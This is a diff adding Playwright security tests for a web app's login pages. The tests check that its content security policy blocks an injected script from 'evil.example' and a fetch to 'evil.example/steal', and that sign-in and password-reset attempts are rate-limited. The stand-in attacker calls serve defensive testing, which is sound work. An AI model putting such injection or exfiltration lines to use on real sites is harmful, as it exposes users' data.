@@ -77,3 +77,47 @@ test("pages cannot be framed by other sites", async ({ page }) => {
   expect(res?.headers()["x-frame-options"]).toBe("DENY");
   expect(res?.headers()["content-security-policy"]).toContain("frame-ancestors 'none'");
 });
+
+test("the content security policy blocks scripts and connections to other sites", async ({ page }) => {
+  await page.goto("/auth/login");
+  const blocked = await page.evaluate(async () => {
+    const scriptBlocked = await new Promise<boolean>((resolve) => {
+      const script = document.createElement("script");
+      script.src = "https://evil.example/x.js";
+      document.addEventListener("securitypolicyviolation", (e) => resolve(e.blockedURI.startsWith("https://evil.example")), { once: true });
+      script.onload = () => resolve(false);
+      document.head.append(script);
+    });
+    const violation = new Promise<string>((resolve) =>
+      document.addEventListener("securitypolicyviolation", (e) => resolve(e.effectiveDirective), { once: true }),
+    );
+    await fetch("https://evil.example/steal").catch(() => null);
+    return { scriptBlocked, fetchBlockedBy: await violation };
+  });
+  expect(blocked).toEqual({ scriptBlocked: true, fetchBlockedBy: "connect-src" });
+});
+
+test("ten failed sign-ins lock that email for 15 minutes, even with the right password", async ({ page }) => {
+  for (let i = 0; i < 10; i++) {
+    await page.goto("/auth/login"); // clears the previous attempt's message
+    await login(page, SEED.emails.parent2, `wrong-password-${i}`);
+    await expect(page.getByText("Incorrect email or password.")).toBeVisible();
+  }
+  await page.goto("/auth/login");
+  await login(page, SEED.emails.parent2);
+  await expect(page.getByText(/too many sign-in attempts/i)).toBeVisible();
+  await expect(page).toHaveURL(/\/auth\/login/);
+});
+
+test("a fourth reset request for one email within an hour is refused", async ({ page }) => {
+  for (let i = 0; i < 3; i++) {
+    await page.goto("/auth/forgot");
+    await page.locator('input[name="email"]').fill("nobody@stjude.test");
+    await page.getByRole("button", { name: /send/i }).click();
+    await expect(page.getByText(/if an account exists/i)).toBeVisible();
+  }
+  await page.goto("/auth/forgot");
+  await page.locator('input[name="email"]').fill("nobody@stjude.test");
+  await page.getByRole("button", { name: /send/i }).click();
+  await expect(page.getByText(/too many reset requests/i)).toBeVisible();
+});
